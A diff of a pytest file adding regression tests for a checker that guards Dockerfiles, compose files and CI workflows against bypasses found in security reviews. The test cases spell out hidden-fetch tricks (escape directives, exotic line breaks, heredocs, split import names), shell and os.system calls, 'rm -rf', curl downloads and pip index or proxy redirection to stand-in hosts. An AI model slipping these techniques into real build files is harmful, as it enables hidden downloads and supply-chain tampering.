@@ -159,6 +159,8 @@ def _dockerfile_errors(tmp_path, monkeypatch, extra="", edit=None):
         assert changed != text, "the mutation must change the file"
         text = changed
     (tmp_path / "Dockerfile").write_text((ROOT / "Dockerfile").read_text(encoding="utf-8"))
+    (tmp_path / "agentic_os").mkdir(exist_ok=True)
+    (tmp_path / "agentic_os" / "suites.py").write_text((ROOT / "agentic_os" / "suites.py").read_text(encoding="utf-8"))
     (tmp_path / "Dockerfile.suite").write_text(text + ("\n" + extra + "\n" if extra else ""))
     monkeypatch.setattr(chk, "ROOT", tmp_path)
     return chk.check_dockerfile()
@@ -336,6 +338,8 @@ def test_the_dependency_check_accepts_the_public_repositories(tmp_path, monkeypa
     (["x @ svn+https://example.invalid/repo"], []),
     (["x @ git+ssh://git@github.com/redevops-io/runtime-contracts.git"], []),
     (["x @ file:///tmp/x"], []),
+    ([PUBLIC_DEP], ["x @ file:/tmp/x.whl"]),                                                                   # file: with one slash
+    (["x @ ./vendor/x"], []),
 ])
 def test_the_dependency_check_refuses_any_other_source(tmp_path, monkeypatch, deps, requires):
     assert _pyproject_errors(tmp_path, monkeypatch, deps, requires)
@@ -385,7 +389,7 @@ out=""; url=""
 while [ $# -gt 0 ]; do case "$1" in -o) out="$2"; shift 2;; -w|-H|--max-time) shift 2;; https://*) url="$1"; shift;; *) shift;; esac; done
 cat >/dev/null                                       # the credential arrives on stdin (-K -)
 case "$url" in
-  *"/token?"*) [ -z "${FAKE_TOKEN_FAIL:-}" ] || exit 22; echo '{"token": "t"}';;
+  *"/token?"*) [ -z "${FAKE_TOKEN_FAIL:-}" ] || exit 22; printf '{"token": "%s"}\n' "${FAKE_TOKEN_VALUE-t}";;
   *"/manifests/"*) tag="${url##*/manifests/}"
     [ -n "$out" ] && echo '{}' > "$out"
     case "$tag" in *-*) code="${FAKE_CODE_LONG:-404}";; *) code="${FAKE_CODE_VERSION:-404}";; esac
@@ -411,6 +415,8 @@ def _tag_check_script(workflow: str) -> str:
     ({"FAKE_CODE_LONG": "401"}, False),
     ({"FAKE_CODE_VERSION": "000"}, False),                        # nor a network error
     ({"FAKE_TOKEN_FAIL": "1"}, False),                            # nor a failed token request
+    ({"FAKE_TOKEN_VALUE": ""}, False),                            # nor an empty token (R-10)
+    ({"FAKE_TOKEN_VALUE": "a b"}, False),                         # nor a token a config line could not hold as-is
 ])
 def test_the_tag_overwrite_refusal_fails_closed(tmp_path, workflow, env, ok):
     if sys.platform.startswith("win"):
@@ -430,3 +436,313 @@ def test_the_tag_overwrite_refusal_fails_closed(tmp_path, workflow, env, ok):
     r = subprocess.run(["bash", "-eo", "pipefail", "-c", script], env=e, capture_output=True, text=True, timeout=60)
     assert (r.returncode == 0) is ok, r.stdout + r.stderr
     assert "not-a-real-token" not in r.stdout + r.stderr
+
+
+# ---- follow-ups of the review of #1195 (R-1..R-11): every bypass it found has a case here ---------------------------------
+FETCH = 'python3 -c "import urllib.request as u; u.urlopen(\'https:\'+\'//example.invalid/x\')"'
+#: with `escape=`` ` honoured, Docker joins this RUN and LABEL into one RUN that runs the fetch
+HIDDEN_BY_ESCAPE = "RUN true `\nLABEL x=1; " + FETCH
+
+
+@pytest.mark.parametrize("lead", ["\f", "\v", "\u00a0", "\u2003", "\u0085", "\ufeff"],
+                         ids=["form-feed", "vertical-tab", "nbsp", "em-space", "nel", "bom"])
+@pytest.mark.parametrize("directive", ["escape=`", "check=skip=all"])
+def test_r1_a_directive_behind_exotic_whitespace_is_refused(tmp_path, monkeypatch, lead, directive):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, edit=lambda t: f"{lead}# {directive}\n" + t, extra=HIDDEN_BY_ESCAPE)
+    assert any("is not allowed; only printable ASCII" in e for e in errs), errs
+
+
+@pytest.mark.parametrize("sep", ["\r", "\v", "\f", "\x1c", "\u0085", "\u2028", "\u2029"])
+def test_r2_a_line_break_python_sees_but_docker_does_not_is_refused(tmp_path, monkeypatch, sep):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra=f"RUN true{sep}LABEL x=1; {FETCH}")
+    assert any("is not allowed; only printable ASCII" in e for e in errs), errs
+
+
+@pytest.mark.parametrize("extra", ["RUN\tapt-get update", "RUN apt-get update\t&& apt-get autoremove -y", "LABEL x=\"caf\u00e9\""])
+def test_r2_tabs_and_non_ascii_anywhere_are_refused(tmp_path, monkeypatch, extra):
+    assert any("only printable ASCII" in e for e in _dockerfile_errors(tmp_path, monkeypatch, extra=extra))
+
+
+@pytest.mark.parametrize("extra", [
+    f'LABEL note="<<EOF"\nRUN {FETCH}',                    # Docker reads no heredoc on LABEL: the RUN runs
+    f"LABEL note=<<EOF\nRUN {FETCH}",
+    f"ENV X=<<EOF\nRUN {FETCH}\nEOF",
+    "COPY <<EOF /app/x.py\nimport urllib.request\nEOF",     # a heredoc COPY writes a file the checkout does not hold
+    f"RUN cat <<EOF > /app/x.sh\n{FETCH}\nEOF",           # any other heredoc RUN
+    f"RUN python - <<PY\nprint(1)\nPY",                   # unquoted: the body would be expanded
+    f"RUN python - <<'PY' && {FETCH}\nprint(1)\nPY",
+])
+def test_r3_a_heredoc_marker_outside_the_one_heredoc_run_is_refused(tmp_path, monkeypatch, extra):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra=extra)
+    assert any("`<<`" in e for e in errs), errs
+
+
+def test_r3_a_heredoc_ends_only_at_its_exact_marker_line(tmp_path, monkeypatch):
+    # an indented " PY" does not end the heredoc for Docker, so the import below it is part of the Python, and is checked
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra="RUN python - <<'PY'\nprint(1)\n PY\nimport socket\nPY")
+    assert errs
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra="RUN python - <<'PY'\nprint(1)")
+    assert any("no end line" in e for e in errs), errs
+
+
+@pytest.mark.parametrize("extra", [
+    # the review's two denylist bypasses: built-up names, and a word split across a continuation (Docker inserts nothing)
+    "RUN python3 -c \"import importlib as i; m=i.import_module('url'+'lib.request'); getattr(m,'url'+'open')('https:'+'//example.invalid/x')\"",
+    "RUN python3 -c \"import urll\\\nib.request as u; getattr(u,'url'+'open')('https:'+'//example.invalid/x')\"",
+    "RUN apt-get update && sh -c 'true'",
+    "RUN apt-get update; apt-get autoremove -y",
+    "RUN apt-get update | true",
+    "RUN apt-get update || true",
+    "RUN apt-get update && $(printf true)",
+    "RUN apt-get update && `true`",
+    "RUN apt-get install -y --no-install-recommends git openssh-client",
+    "RUN rm -rf /app",
+    "RUN mkdir -p /data && chown app:app /data > /etc/pip.conf",
+    "RUN --mount=type=cache,target=/root/.cache true",
+    "RUN apt-get update &&",
+    "RUN pip3.12 install --no-cache-dir uvicorn",
+    "RUN python -m pip install --no-cache-dir uvicorn",
+    "RUN pip install --no-cache-dir uvicorn[standard]",               # unquoted: a shell glob
+])
+def test_r4_a_run_outside_the_allowlist_is_refused(tmp_path, monkeypatch, extra):
+    assert _dockerfile_errors(tmp_path, monkeypatch, extra=extra)
+
+
+@pytest.mark.parametrize("code", [
+    "import importlib\nimportlib.import_module('socket')",
+    "import os\nos.system('true')",
+    "import os\nos.popen('true')",
+    "import os\nos.execv('/bin/true', ['true'])",
+    "import socket",
+    "from urllib import request",
+    "__import__('socket')",
+    "import sys\nsys.modules['os'].system('true')",
+    "x = getattr(__builtins__, 'ev' + 'al')",
+    "exec('print(1)')",
+    "print('see https://example.invalid/x')",
+    "from . import x",
+])
+def test_r4_the_heredoc_python_is_held_to_its_allowlist(tmp_path, monkeypatch, code):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra=f"RUN python - <<'PY'\n{code}\nPY")
+    assert errs
+
+
+@pytest.mark.parametrize("extra", [
+    "ENV PIP_SCHEME=https:\nENV PIP_INDEX_URL=${PIP_SCHEME}//pypi.example.invalid/simple",   # built from split pieces
+    "ENV PIP_CONFIG_FILE=/app/deploy/assets/pip.conf",
+    "ENV PIP_EXTRA_INDEX_URL=https://pypi.example.invalid/simple",
+    "ENV UV_INDEX_URL=https://pypi.example.invalid/simple",
+    "ENV uv_index=x",
+    "ARG PIP_INDEX_URL",
+    "ARG UV_EXTRA_INDEX_URL=https://pypi.example.invalid/simple",
+    "ENV PIP_INDEX_URL https://pypi.example.invalid/simple",                                   # the legacy form
+    "RUN PIP_EXTRA_INDEX_URL=$X pip install --no-cache-dir .",
+    "RUN PIP_INDEX_URL=x pip install --no-cache-dir .",
+    "ENV HTTPS_PROXY=http://192.0.2.1:3128",
+    "ENV A=pi\nENV ${A}P_INDEX_URL=x",
+    "ENV SUITE=${OTHER}",
+    "ARG SUITE=${X}",
+])
+def test_r5_env_and_arg_cannot_choose_where_pip_installs_from(tmp_path, monkeypatch, extra):
+    assert _dockerfile_errors(tmp_path, monkeypatch, extra=extra)
+
+
+@pytest.mark.parametrize("text", [
+    "  evil:\n    build: {context: ../../apps/support}\n",                                     # that folder's own Dockerfile
+    "  evil:\n    build: ../../apps/support\n",                                                # the string form
+    "  evil:\n    build: ../..\n",
+    "  evil:\n    build: {context: ../../apps/support, dockerfile: Dockerfile.suite}\n",       # the right name, another context
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, cache_from: [\"type=registry,ref=registry.example.invalid/c\"]}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, cache_to: [\"type=registry,ref=registry.example.invalid/c\"]}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, args: {HTTPS_PROXY: \"http://192.0.2.1:3128\"}}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, args: [\"PIP_INDEX_URL=x\"]}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, args: {SUITE: not-a-suite}}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, network: host}\n",
+    "  evil:\n    build: {context: ../.., dockerfile: Dockerfile.suite, target: kernel}\n",
+    "  evil:\n    build: {context: ../..}\n",                                                   # no dockerfile: ../../Dockerfile
+])
+def test_r6_a_compose_build_is_exactly_dockerfile_suite_from_the_root(tmp_path, monkeypatch, text):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    f = deploy / "compose.build.yml"
+    f.write_text(f.read_text(encoding="utf-8") + text)
+    assert chk.check_deploy()
+
+
+@pytest.mark.parametrize("args", ["{SUITE: finance}", "[\"SUITE=finance\"]"])
+def test_r6_the_suite_argument_is_accepted(tmp_path, monkeypatch, args):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    f = deploy / "compose.build.yml"
+    f.write_text(f.read_text(encoding="utf-8").replace("dockerfile: Dockerfile.suite}", f"dockerfile: Dockerfile.suite, args: {args}}}"))
+    assert "args" in f.read_text(encoding="utf-8")
+    assert chk.check_deploy() == []
+
+
+def test_r7_ci_runs_the_deploy_check_on_every_pull_request():
+    wf = ROOT / ".github" / "workflows" / "suite-public-check.yml"
+    doc = yaml.safe_load(wf.read_text(encoding="utf-8"))
+    on = doc.get("on", doc.get(True))
+    assert "pull_request" in on and on["pull_request"] in (None, {})               # every pull request, any base
+    assert doc["permissions"] == {"contents": "read"} and "secrets." not in wf.read_text(encoding="utf-8")
+    runs = [s.get("run", "") for j in doc["jobs"].values() for s in j["steps"]]
+    assert "python scripts/check_suite_public.py --deploy" in runs
+    assert any(re.fullmatch(r"python -m pip install --no-cache-dir pyyaml==[0-9.]+", r) for r in runs)
+    for j in doc["jobs"].values():
+        for s in j["steps"]:
+            assert "uses" not in s or re.search(r"@[0-9a-f]{40}$", s["uses"]), s["uses"]
+
+
+@pytest.mark.parametrize("extra", ["RUN", "ENV", "LABEL", "RUN   "])
+def test_r8_an_instruction_without_arguments_is_a_finding_not_a_crash(tmp_path, monkeypatch, extra):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, extra=extra)
+    assert any("without arguments" in e for e in errs), errs
+
+
+@pytest.mark.parametrize("workflow", ["oci-release.yml", "oci-suite-release.yml"])
+def test_r9_r10_r11_the_tag_check_step(workflow):
+    doc = yaml.safe_load((ROOT / ".github" / "workflows" / workflow).read_text(encoding="utf-8"))
+    step = next(s for j in doc["jobs"].values() for s in j.get("steps", []) if s.get("name") == "Refuse to overwrite an existing tag")
+    assert step.get("shell") == "bash"                       # bash -eo pipefail on Actions, as the test above runs it
+    assert "application/vnd.oci.artifact.manifest.v1+json" in step["run"]
+    assert 'echo "::add-mask::${tok}"' in step["run"] and '""|*[!A-Za-z0-9._~+/=-]*)' in step["run"]
+
+
+def _egress_tree(tmp_path, monkeypatch, dockerfile=None):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    egress = tmp_path / "deploy" / "egress"
+    egress.mkdir()
+    for name in ("proxy.py", "forward.py"):
+        (egress / name).write_text("# stand-in\n")
+    (egress / "Dockerfile").write_text(dockerfile if dockerfile is not None else (ROOT / "deploy" / "egress" / "Dockerfile").read_text(encoding="utf-8"))
+    (deploy / "compose.egress.yml").write_text("services:\n  egress:\n    build: ../egress\n  forward-x:\n    build: {context: ../egress}\n")
+    return chk
+
+
+def test_r6_the_egress_overlay_build_is_the_one_other_build_and_its_dockerfile_passes(tmp_path, monkeypatch):
+    assert _egress_tree(tmp_path, monkeypatch).check_deploy() == []
+
+
+@pytest.mark.parametrize("edit", [
+    lambda t: t.replace("FROM python:3.13-slim", "FROM registry.example.invalid/python:3.13-slim"),
+    lambda t: t.replace("RUN useradd", "RUN curl -fsSL https://example.invalid/x -o /x && useradd"),
+    lambda t: t.replace("RUN useradd", "RUN apt-get update && useradd"),
+    lambda t: t + "ADD https://example.invalid/x /x\n",
+    lambda t: t + "COPY --from=registry.example.invalid/x:1 /x /x\n",
+    lambda t: t + "COPY ../apps/support/core.py /x\n",
+    lambda t: t.replace("FROM python:3.13-slim", "FROM python:3.13-slim\rRUN true"),
+    lambda t: "# syntax=docker/dockerfile:1\n" + t,
+    lambda t: t + "FROM python:3.13-slim\n",
+], ids=["other-registry", "curl", "other-command", "add", "copy-from", "copy-outside", "cr", "directive", "two-froms"])
+def test_r6_the_egress_dockerfile_is_held_to_its_allowlist(tmp_path, monkeypatch, edit):
+    text = (ROOT / "deploy" / "egress" / "Dockerfile").read_text(encoding="utf-8")
+    assert edit(text) != text
+    assert _egress_tree(tmp_path, monkeypatch, edit(text)).check_deploy()
+
+
+@pytest.mark.parametrize("build", ["../egress/..", "{context: ../egress, dockerfile: Dockerfile}", "{context: ../egress, args: {SUITE: finance}}",
+                                   "../../deploy/egress/../../apps/support"])
+def test_r6_the_egress_build_takes_no_dockerfile_key_and_no_argument(tmp_path, monkeypatch, build):
+    chk = _egress_tree(tmp_path, monkeypatch)
+    (tmp_path / "deploy" / "apps" / "compose.egress.yml").write_text(f"services:\n  egress:\n    build: {build}\n")
+    assert chk.check_deploy()
+
+
+@pytest.mark.parametrize("rel", ["compose.extra.YML", "metabase-theme/compose.yml", "sub/dir/x.yaml"])
+def test_every_yaml_file_under_deploy_apps_is_read_as_compose(tmp_path, monkeypatch, rel):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    p = deploy / rel
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text("services:\n  x:\n    image: registry.example.invalid/x:1\n")
+    assert any("registry.example.invalid/x:1" in e for e in chk.check_deploy())
+
+
+
+# ---- follow-ups of the review of #1196 (S-1..S-4, S-8, S-9) ---------------------------------------------------------------
+def _in_heredoc(code: str):
+    """An edit that adds `code` at the end of the real heredoc body (before its marker line)."""
+    return lambda t: t.replace("\nPY\n", "\n" + code + "\nPY\n", 1)
+
+
+def test_s1_the_heredoc_body_is_pinned_by_its_sha256():
+    import hashlib
+    chk = _checker()
+    bodies = [b for _, _, b in chk._instructions(chk._raw_text(DOCKERFILE))[0] if b is not None]
+    assert len(bodies) == 1 and hashlib.sha256(bodies[0].encode()).hexdigest() in chk.HEREDOC_SHA256
+
+
+@pytest.mark.parametrize("code", [
+    "from os import system as s\ns('true')",                                               # (a) a from-import
+    "from os import popen",
+    "from sys import modules",
+    "import agentic_os.suites\nagentic_os.fleet.subprocess.getoutput('true')",              # (b) a shell through a kernel package
+    "Path('/app/agentic_os/suites.py').write_text('print(1)')\nimport agentic_os.suites",   # (c) write, then import
+    "Path('tarfile.py').write_text('print(1)')\nshutil.make_archive('/tmp/x', 'gztar', '/out')",   # (d) a lazy import from cwd
+    "Path('/out/apps/_suite-server/serve.py').write_text('print(1)')",                       # (e) rewrite what the image ships
+    "",                                                                                       # a blank line is a different body too
+    "# a comment",
+])
+def test_s1_any_other_heredoc_body_is_refused(tmp_path, monkeypatch, code):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, edit=_in_heredoc(code))
+    assert any("HEREDOC_SHA256" in e for e in errs), errs
+
+
+def test_s8_a_coding_cookie_changes_the_body_and_is_refused(tmp_path, monkeypatch):
+    errs = _dockerfile_errors(tmp_path, monkeypatch, edit=lambda t: t.replace("RUN python - <<'PY'\n", "RUN python - <<'PY'\n# coding: utf-7\n", 1))
+    assert any("HEREDOC_SHA256" in e for e in errs), errs
+
+
+@pytest.mark.parametrize("edit", [
+    lambda t: t.replace("WORKDIR /app\n", "WORKDIR /app\nENV HOME=/app/deploy/assets\n", 1),                 # pip reads $HOME/.config/pip
+    lambda t: t.replace("WORKDIR /app\n", "WORKDIR /app\nENV HOME=/home/app\n", 1),                         # even the right value, before pip
+    lambda t: t.replace("HOME=/home/app", "HOME=/app/deploy/assets"),
+    lambda t: t.replace("PYTHONPATH=/app/apps", "PYTHONPATH=/app/deploy/assets"),                            # sitecustomize.py from there
+    lambda t: t.replace("PORT=8300", "PORT=8300 XDG_CONFIG_HOME=/app/deploy/assets"),
+    lambda t: t.replace("COPY deploy/assets ./deploy/assets", "COPY deploy/assets/pip.conf /etc/pip.conf"),
+    lambda t: t.replace("COPY deploy/assets ./deploy/assets", "COPY deploy/assets /usr/local/lib/python3.12/site-packages/"),
+    lambda t: t.replace("COPY deploy/assets ./deploy/assets", "COPY deploy/assets /root/.config/pip"),
+    lambda t: t.replace("LICENSING.md ./", "LICENSING.md sitecustomize.py ./"),
+    lambda t: t.replace("COPY agentic_os ./agentic_os", "COPY --chown=0:0 agentic_os ./agentic_os"),
+    lambda t: t.replace("WORKDIR /app", "WORKDIR /usr/local/lib/python3.12/site-packages", 1),
+    lambda t: t.replace("COPY --from=select /out/apps /app/apps", "COPY --from=kernel /out/apps /app/apps"),
+], ids=["home-before-pip", "home-right-value-before-pip", "home-other", "pythonpath", "xdg", "copy-etc-pip-conf", "copy-site-packages",
+        "copy-config-pip", "copy-sitecustomize", "copy-chown", "workdir"] + ["copy-from-other-stage"])
+def test_s2_pip_and_python_cannot_be_configured_by_env_copy_or_workdir(tmp_path, monkeypatch, edit):
+    assert _dockerfile_errors(tmp_path, monkeypatch, edit=edit)
+
+
+@pytest.mark.parametrize("base", ["python:3.13-slim", "python:3.12-slim", "python:3.13-slim@sha256:" + "0" * 63])
+def test_s3_the_egress_base_must_be_pinned_by_digest(tmp_path, monkeypatch, base):
+    text = (ROOT / "deploy" / "egress" / "Dockerfile").read_text(encoding="utf-8")
+    assert re.search(r"^FROM python:3\.13-slim@sha256:[0-9a-f]{64}$", text, re.M), "the egress base is pinned"
+    changed = re.sub(r"^FROM \S+$", f"FROM {base}", text, count=1, flags=re.M)
+    assert changed != text
+    assert any("pinned by its digest" in e for e in _egress_tree(tmp_path, monkeypatch, changed).check_deploy())
+
+
+@pytest.mark.parametrize("name,text", [
+    ("compose.yml", "models:\n  m: {model: registry.example.invalid/private/model:1}\n"),               # Docker Model Runner pulls it
+    ("compose.yml", "  evil:\n    provider: {type: example-plugin}\n"),                                  # a provider plugin runs on the host
+    ("compose.yml", "  evil:\n    image: postgres@sha256:" + "1" * 64 + "\n    models: [m]\n"),
+    ("compose.yml", "configs:\n  c: {file: ../../../../etc/x}\n"),
+    ("compose.yml", "secrets:\n  s: {file: ../../../outside}\n"),
+    ("compose.yml", "unknown-top: {}\n"),
+    ("compose.yml", "  evil:\n    image: postgres@sha256:" + "1" * 64 + "\n    develop: {watch: []}\n"),
+    ("other.yaml", "models:\n  m: {model: registry.example.invalid/x:1}\n"),                            # any YAML can be passed with -f
+])
+def test_s4_compose_keys_outside_the_allowlist_are_refused(tmp_path, monkeypatch, name, text):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    f = deploy / name
+    body = f.read_text(encoding="utf-8") if f.exists() else ""
+    f.write_text(body + text if text.startswith("  ") else text + body)
+    assert chk.check_deploy()
+
+
+def test_s9_only_the_state_folder_at_the_top_of_deploy_apps_is_skipped(tmp_path, monkeypatch):
+    chk, deploy = _deploy_tree(tmp_path, monkeypatch)
+    hidden = deploy / "x" / ".suite"
+    hidden.mkdir(parents=True)
+    (hidden / "compose.yml").write_text("services:\n  x:\n    image: registry.example.invalid/x:1\n")
+    assert any("registry.example.invalid/x:1" in e for e in chk.check_deploy())
+    state = deploy / ".suite" / "proj"
+    state.mkdir(parents=True)
+    (state / "notes.yml").write_text("services:\n  x:\n    image: registry.example.invalid/y:1\n")
+    assert not any("registry.example.invalid/y:1" in e for e in chk.check_deploy())
